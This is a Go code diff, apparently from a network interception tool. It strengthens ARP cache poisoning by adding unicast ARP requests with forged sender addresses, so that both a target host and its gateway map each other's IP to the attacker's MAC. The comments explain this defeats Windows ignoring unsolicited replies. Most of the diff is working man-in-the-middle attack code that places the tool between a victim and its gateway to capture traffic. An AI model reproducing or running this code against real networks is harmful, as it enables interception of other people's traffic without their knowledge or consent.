@@ -664,6 +664,21 @@ func (e *Engine) sendSpoofPackets() error {
 		return err
 	}
 
+	// Windows ignores unsolicited op=2 replies, so reinforce both poisons with
+	// unicast op=1 requests: per RFC 826 a host updates its <SPA,SHA> cache
+	// entry from any ARP packet it processes, and TPA = its own IP guarantees
+	// the request is processed. THA stays all-zero as requests require. Frames
+	// are sourced from HostMAC so the session capture filter ignores them; the
+	// target's/gateway's answers to these requests are legitimate capture input.
+	// Ask Target about TargetIP while claiming SPA=GatewayIP/SHA=HostMAC.
+	if err := e.sendARPFrame(1, hostMAC, hostMAC, gatewayIP, targetMAC, zeroEthMAC, targetIP); err != nil {
+		return err
+	}
+	// Ask Gateway about GatewayIP while claiming SPA=TargetIP/SHA=HostMAC.
+	if err := e.sendARPFrame(1, hostMAC, hostMAC, targetIP, gatewayMAC, zeroEthMAC, gatewayIP); err != nil {
+		return err
+	}
+
 	if gatewayIPv6 == nil {
 		return nil
 	}
@@ -756,9 +771,18 @@ func (e *Engine) sendARP(srcMAC net.HardwareAddr, srcIP net.IP, dstMAC net.Hardw
 	return e.sendARPFrom(srcMAC, srcMAC, srcIP, dstMAC, dstIP)
 }
 
-// sendARPFrom sends an ARP reply whose Ethernet source and ARP SHA may differ.
+// sendARPFrom sends an ARP reply (op=2) whose Ethernet source and ARP SHA may
+// differ. Healing paths use it to advertise the real gateway/target MACs.
 func (e *Engine) sendARPFrom(ethSrc, arpSrcMAC net.HardwareAddr, srcIP net.IP, dstMAC net.HardwareAddr, dstIP net.IP) error {
-	frame, err := buildARPFrameFrom(2, ethSrc, arpSrcMAC, srcIP, dstMAC, dstMAC, dstIP)
+	return e.sendARPFrame(2, ethSrc, arpSrcMAC, srcIP, dstMAC, dstMAC, dstIP)
+}
+
+// sendARPFrame sends an ARP frame with an explicit op and target hardware
+// address (THA). Requests (op=1) carry the all-zero THA; replies (op=2)
+// address THA to the destination. The Ethernet source and ARP SHA may differ
+// so healing frames can advertise real MACs while sourced from HostMAC.
+func (e *Engine) sendARPFrame(op uint16, ethSrc, arpSrcMAC net.HardwareAddr, srcIP net.IP, dstMAC, tha net.HardwareAddr, dstIP net.IP) error {
+	frame, err := buildARPFrameFrom(op, ethSrc, arpSrcMAC, srcIP, dstMAC, tha, dstIP)
 	if err != nil {
 		return err
 	}
